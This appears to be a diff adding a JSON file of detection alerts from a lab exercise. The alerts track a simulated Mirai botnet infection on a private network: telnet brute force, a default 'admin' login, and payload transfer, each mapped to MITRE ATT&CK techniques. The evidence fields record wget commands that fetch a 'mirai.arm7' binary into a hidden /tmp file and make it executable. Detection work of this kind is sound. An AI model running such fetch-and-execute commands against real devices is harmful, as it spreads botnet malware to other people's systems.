@@ -1,0 +1,66 @@
+[
+  {
+    "timestamp": "2026-12-23T19:45:55Z",
+    "alert_id": "MIRAI-RULE-01",
+    "severity": "MEDIUM",
+    "rule_triggered": "RULE-01: Telnet Brute-Force Detected",
+    "mitre_attack": [
+      "T1110"
+    ],
+    "source_ip": "172.28.0.20",
+    "target_ip": "172.28.0.10",
+    "evidence": {
+      "failed_attempts": 2
+    }
+  },
+  {
+    "timestamp": "2026-12-23T19:45:55Z",
+    "alert_id": "MIRAI-RULE-02",
+    "severity": "HIGH",
+    "rule_triggered": "RULE-02: Successful Login After Brute-Force / Default Account",
+    "mitre_attack": [
+      "T1078.001"
+    ],
+    "source_ip": "172.28.0.20",
+    "target_ip": "172.28.0.10",
+    "evidence": {
+      "compromised_user": "admin",
+      "prior_failed_logins": 22
+    }
+  },
+  {
+    "timestamp": "2026-12-23T19:45:55Z",
+    "alert_id": "MIRAI-RULE-03",
+    "severity": "HIGH",
+    "rule_triggered": "RULE-03: Ingress Tool Transfer / Payload Execution",
+    "mitre_attack": [
+      "T1105"
+    ],
+    "source_ip": "172.28.0.20",
+    "target_ip": "172.28.0.10",
+    "evidence": {
+      "command": "wget http://172.28.0 -O /tmp/.bot && chmod +x /tmp/.bot && ls -la /tmp/.bot"
+    }
+  },
+  {
+    "timestamp": "2026-12-23T19:45:55Z",
+    "alert_id": "MIRAI-CHAIN-001",
+    "severity": "CRITICAL",
+    "rule_triggered": "RULE-04: Mirai Infection Kill Chain",
+    "mitre_attack": [
+      "T1110",
+      "T1078.001",
+      "T1105"
+    ],
+    "source_ip": "172.28.0.20",
+    "target_ip": "172.28.0.10",
+    "evidence": {
+      "failed_logins": 22,
+      "compromised_user": "admin",
+      "payload_commands": [
+        "wget http://172.28.0 -O /tmp/.bot && chmod +x /tmp/.bot && ls -la /tmp/.bot",
+        "wget http://172.28.0.20/mirai.arm7 -O /tmp/.bot && chmod +x /tmp/.bot && ls -la /tmp/.bot"
+      ]
+    }
+  }
+]
